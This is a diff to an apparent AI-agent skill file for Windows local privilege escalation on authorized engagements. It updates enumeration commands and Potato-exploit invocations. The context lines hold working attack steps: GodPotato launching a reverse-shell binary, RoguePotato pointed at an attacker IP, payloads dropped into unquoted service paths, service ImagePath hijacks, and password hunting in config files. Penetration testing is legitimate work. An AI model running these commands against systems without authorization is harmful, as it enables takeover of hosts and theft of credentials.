@@ -1,7 +1,7 @@
 ---
 name: godmode-windows-privesc
 description: "Windows local privilege escalation for authorized engagements: exploit service misconfigurations (unquoted service paths, weak service/registry ACLs, modifiable binaries), DLL search-order hijacking, the Potato family for SeImpersonate/SeAssignPrimaryToken abuse (JuicyPotato, PrintSpoofer, RoguePotato, GodPotato, DCOMPotato, JuicyPotatoNG), UAC bypasses (fodhelper, computerdefaults, sdclt, ICMLuaUtil), access-token theft/impersonation, AlwaysInstallElevated, autorun/startup abuse, and credential/registry hunting. Covers enumeration with winPEAS, PowerUp, SharpUp, and accesschk. Load when you have a shell or service account on Windows and need SYSTEM/admin, or are triaging a Windows local-privesc path."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: privesc
 surface: "Windows host (local privilege escalation)"
@@ -127,6 +127,12 @@ sources:
   - title: "hfiref0x — UACME (UAC bypass technique index)"
     url: "https://github.com/hfiref0x/UACME"
     kind: tool
+  - title: "Microsoft — WMIC removal from Windows (KB5067470; deprecated/Feature on Demand, off by default on 24H2+)"
+    url: "https://support.microsoft.com/topic/e9e83c7f-4992-477f-ba1d-96f694b8665d"
+    kind: docs
+  - title: "antonioCoco — RoguePotato (usage: -r, -e, -l, -c)"
+    url: "https://github.com/antonioCoco/RoguePotato"
+    kind: tool
 ---
 
 # Windows Local Privilege Escalation — Offensive Methodology
@@ -177,8 +183,10 @@ accesschk.exe /accepteula -uwdqs "Authenticated Users" c:\   :: writable dirs
 
 ```cmd
 systeminfo                                   :: OS build + hotfixes (patch gap)
-wmic service get name,pathname,startmode     :: service paths (unquoted?)
-sc qc <service>                              :: binary path + start account
+wmic service get name,pathname,startmode     :: service paths (unquoted?) [wmic deprecated; see note]
+:: wmic is removed/off by default on Win11 24H2+ (KB5067470, a Feature on Demand). PowerShell equivalent:
+::   Get-CimInstance Win32_Service | Select Name,PathName,StartMode,StartName
+sc qc <service>                              :: binary path + start account (built-in, always present)
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 dir /s *.config *.xml *.ini 2>nul | findstr /i "pass pwd cred"
@@ -224,7 +232,7 @@ GodPotato-NET4.exe -cmd "C:\windows\temp\rev.exe"
 :: JuicyPotatoNG — modern JuicyPotato revival (CLSID + port 10247 trick) for newer builds.
 JuicyPotatoNG.exe -t * -p "C:\windows\system32\cmd.exe" -a "/c whoami"
 :: RoguePotato — needs an external OXID resolver redirect (port 135). Server 2019.
-RoguePotato.exe -r <attacker-ip> -c "{CLSID}" -l 9999
+RoguePotato.exe -r <attacker-ip> -e "C:\windows\system32\cmd.exe" -l 9999   # -e (program to launch) is required
 ```
 
 Choice guide: **GodPotato** first (widest 2012→2022 / 8→11 coverage, SeImpersonate). **PrintSpoofer** when spooler is running on 2016–2019. **JuicyPotatoNG/DCOMPotato** when the classic COM path is patched or spooler is off. Classic **JuicyPotato** only on older builds (≤ Server 2016 / Win10 1809).
@@ -264,7 +272,7 @@ reg add HKLM\SYSTEM\CurrentControlSet\Services\<svc> /v ImagePath /t REG_EXPAND_
 A service path like `C:\Program Files\My App\svc.exe` with no quotes makes Windows try `C:\Program.exe`, then `C:\Program Files\My.exe`, etc. If you can write to any gap directory:
 
 ```cmd
-wmic service get name,pathname,startmode | findstr /i /v "c:\windows\\" | findstr /i /v """
+Get-CimInstance Win32_Service | ? { $_.PathName -notmatch '^"?C:\\Windows' } | Select Name,PathName,StartMode  # wmic alt (wmic gone on 24H2+)
 :: writable gap? drop payload named for the first space-truncated token:
 copy payload.exe "C:\Program Files\My.exe"
 sc stop <svc> & sc start <svc>
@@ -311,7 +319,7 @@ dir C:\Windows\Panther\unattend.xml C:\Windows\system32\sysprep\*.xml 2>nul
 
 ## Command Arsenal
 
-The curated commands above cover the common path. The **full, copy-paste arsenal** — every enumeration one-liner, the complete Potato selection matrix with exact invocations, service/registry/unquoted-path/DLL-hijack exploitation, AlwaysInstallElevated MSI build, token-theft primitives, SeBackup/SeRestore/SeTakeOwnership abuse, stored-credential hunting (GPP cpassword, autologon, PuTTY/WinSCP/VNC, WSL/`cmdkey`), scheduled-task and autorun abuse, and offline parsing — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the exhaustive set for a specific primitive. **Always check `whoami /priv` before dropping Potato tooling, restore every service/registry/binary you change, and verify any kernel CVE against `systeminfo` hotfixes + the MSRC advisory before firing.**
+The curated commands above cover the common path. The **full, copy-paste arsenal** — every enumeration one-liner, the complete Potato selection matrix with exact invocations, service/registry/unquoted-path/DLL-hijack exploitation, AlwaysInstallElevated MSI build, token-theft primitives, SeBackup/SeRestore/SeTakeOwnership abuse, stored-credential hunting (GPP cpassword, autologon, PuTTY/WinSCP/VNC, WSL/`cmdkey`), scheduled-task and autorun abuse, and offline parsing — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the full set for a specific primitive. **Always check `whoami /priv` before dropping Potato tooling, restore every service/registry/binary you change, and verify any kernel CVE against `systeminfo` hotfixes + the MSRC advisory before firing.**
 
 ---
 
